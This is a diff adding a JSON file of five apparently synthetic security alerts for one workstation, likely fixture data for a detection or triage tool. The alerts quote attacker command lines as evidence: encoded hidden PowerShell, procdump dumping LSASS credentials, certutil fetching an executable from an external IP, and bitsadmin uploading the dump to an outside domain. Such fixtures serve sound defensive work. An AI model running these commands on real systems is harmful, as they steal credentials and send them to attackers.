@@ -1,0 +1,190 @@
+[
+  {
+    "alertId": "da-20260419-00001",
+    "title": "Suspicious PowerShell encoded command execution",
+    "category": "Execution",
+    "severity": "High",
+    "status": "New",
+    "mitreTechniques": [
+      "T1059.001"
+    ],
+    "description": "A PowerShell process was launched with a Base64-encoded command (-Enc flag) in hidden window mode. This is a common technique used by attackers to obfuscate malicious scripts.",
+    "machineId": "ws-042-machine-guid",
+    "machineName": "WS-042",
+    "evidence": [
+      {
+        "entityType": "Process",
+        "processId": 6732,
+        "processCommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==",
+        "parentProcessId": 3724,
+        "parentProcessName": "explorer.exe"
+      }
+    ],
+    "firstEventTime": "2026-04-19T08:25:01Z",
+    "lastEventTime": "2026-04-19T08:25:05Z",
+    "resolvedTime": null,
+    "detectorId": "defender-av-behavioral",
+    "deviceName": "WS-042",
+    "affectedUser": "svc_backup",
+    "localIPAddress": "10.0.1.42",
+    "initiatingProcessName": "powershell.exe"
+  },
+  {
+    "alertId": "da-20260419-00002",
+    "title": "Credential dumping tool detected: procdump targeting LSASS",
+    "category": "CredentialAccess",
+    "severity": "Critical",
+    "status": "New",
+    "mitreTechniques": [
+      "T1003.001"
+    ],
+    "description": "The Sysinternals ProcDump tool was used to create a full memory dump of the Local Security Authority Subsystem Service (lsass.exe). Attackers use LSASS dumps to extract plaintext passwords and NTLM hashes offline.",
+    "machineId": "ws-042-machine-guid",
+    "machineName": "WS-042",
+    "evidence": [
+      {
+        "entityType": "Process",
+        "processId": 15394,
+        "processCommandLine": "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+        "parentProcessId": 11024,
+        "parentProcessName": "cmd.exe"
+      },
+      {
+        "entityType": "File",
+        "filePath": "C:\\Windows\\Temp\\lsass.dmp",
+        "fileSize": 52428800,
+        "sha256": "9F86D081884C7D659A2FEAA0C55AD015A3BF4F1B2B0B822CD15D6C15B0F00A08"
+      }
+    ],
+    "firstEventTime": "2026-04-19T08:27:44Z",
+    "lastEventTime": "2026-04-19T08:27:52Z",
+    "resolvedTime": null,
+    "detectorId": "defender-edr-credential-theft",
+    "deviceName": "WS-042",
+    "affectedUser": "svc_backup",
+    "localIPAddress": "10.0.1.42",
+    "initiatingProcessName": "procdump64.exe",
+    "fileName": "C:\\Windows\\Temp\\lsass.dmp",
+    "filePath": "C:\\Windows\\Temp\\lsass.dmp"
+  },
+  {
+    "alertId": "da-20260419-00003",
+    "title": "Suspicious process memory access to lsass.exe",
+    "category": "CredentialAccess",
+    "severity": "Critical",
+    "status": "New",
+    "mitreTechniques": [
+      "T1003.001"
+    ],
+    "description": "A non-system process (procdump64.exe) requested PROCESS_ALL_ACCESS (0x1fffff) on lsass.exe. This level of access is not required for legitimate use and strongly indicates credential theft attempt.",
+    "machineId": "ws-042-machine-guid",
+    "machineName": "WS-042",
+    "evidence": [
+      {
+        "entityType": "Process",
+        "processId": 15394,
+        "processName": "procdump64.exe",
+        "processPath": "C:\\Windows\\Temp\\procdump64.exe"
+      },
+      {
+        "entityType": "Process",
+        "processId": 704,
+        "processName": "lsass.exe",
+        "processPath": "C:\\Windows\\System32\\lsass.exe",
+        "note": "Target process \u00e2\u20ac\u201d LSASS holds all active session credentials"
+      }
+    ],
+    "grantedAccess": "0x1fffff",
+    "firstEventTime": "2026-04-19T08:27:45Z",
+    "lastEventTime": "2026-04-19T08:27:45Z",
+    "resolvedTime": null,
+    "detectorId": "defender-edr-lsass-protection",
+    "deviceName": "WS-042",
+    "affectedUser": "svc_backup",
+    "localIPAddress": "10.0.1.42",
+    "initiatingProcessName": "procdump64.exe"
+  },
+  {
+    "alertId": "da-20260419-00004",
+    "title": "Living-off-the-land binary used for file download: certutil",
+    "category": "DefenseEvasion",
+    "severity": "High",
+    "status": "New",
+    "mitreTechniques": [
+      "T1105",
+      "T1218.003"
+    ],
+    "description": "certutil.exe, a legitimate Windows binary, was used with the -urlcache and -split flags to download an executable from an external IP address. This is a known LOLBin (Living-Off-the-Land Binary) technique to bypass application whitelisting.",
+    "machineId": "ws-042-machine-guid",
+    "machineName": "WS-042",
+    "evidence": [
+      {
+        "entityType": "Process",
+        "processId": 19713,
+        "processCommandLine": "certutil.exe -urlcache -split -f http://185.220.101.45:8080/tool.exe C:\\Windows\\Temp\\tool.exe",
+        "parentProcessName": "cmd.exe"
+      },
+      {
+        "entityType": "NetworkConnection",
+        "remoteUrl": "http://185.220.101.45:8080/tool.exe",
+        "remoteIp": "185.220.101.45",
+        "remotePort": 8080
+      }
+    ],
+    "firstEventTime": "2026-04-19T08:29:02Z",
+    "lastEventTime": "2026-04-19T08:29:08Z",
+    "resolvedTime": null,
+    "detectorId": "defender-av-lolbin",
+    "deviceName": "WS-042",
+    "affectedUser": "svc_backup",
+    "localIPAddress": "10.0.1.42",
+    "initiatingProcessName": "certutil.exe",
+    "remoteIPAddress": "185.220.101.45"
+  },
+  {
+    "alertId": "da-20260419-00005",
+    "title": "Possible data exfiltration over HTTPS to suspicious external domain",
+    "category": "Exfiltration",
+    "severity": "Critical",
+    "status": "New",
+    "mitreTechniques": [
+      "T1041",
+      "T1071.001"
+    ],
+    "description": "bitsadmin.exe initiated an HTTPS upload of a large file (lsass.dmp, ~50MB) to the domain cdn-delivery-fast.net which has no prior network history in this environment. The domain was registered 14 days ago and resolves to a Tor-adjacent IP range.",
+    "machineId": "ws-042-machine-guid",
+    "machineName": "WS-042",
+    "evidence": [
+      {
+        "entityType": "Process",
+        "processId": 23572,
+        "processCommandLine": "bitsadmin /transfer exfiljob /upload http://cdn-delivery-fast.net/upload C:\\Windows\\Temp\\lsass.dmp",
+        "parentProcessName": "cmd.exe"
+      },
+      {
+        "entityType": "NetworkConnection",
+        "remoteUrl": "https://cdn-delivery-fast.net/upload",
+        "remoteIp": "104.18.22.45",
+        "remotePort": 443,
+        "bytesSent": 52428800,
+        "domainRegistrationAge": "14 days"
+      },
+      {
+        "entityType": "File",
+        "filePath": "C:\\Windows\\Temp\\lsass.dmp",
+        "fileSize": 52428800
+      }
+    ],
+    "firstEventTime": "2026-04-19T08:30:52Z",
+    "lastEventTime": "2026-04-19T08:31:10Z",
+    "resolvedTime": null,
+    "detectorId": "defender-edr-exfiltration",
+    "deviceName": "WS-042",
+    "affectedUser": "svc_backup",
+    "localIPAddress": "10.0.1.42",
+    "initiatingProcessName": "bitsadmin",
+    "remoteIPAddress": "104.18.22.45",
+    "fileName": "C:\\Windows\\Temp\\lsass.dmp",
+    "filePath": "C:\\Windows\\Temp\\lsass.dmp"
+  }
+]
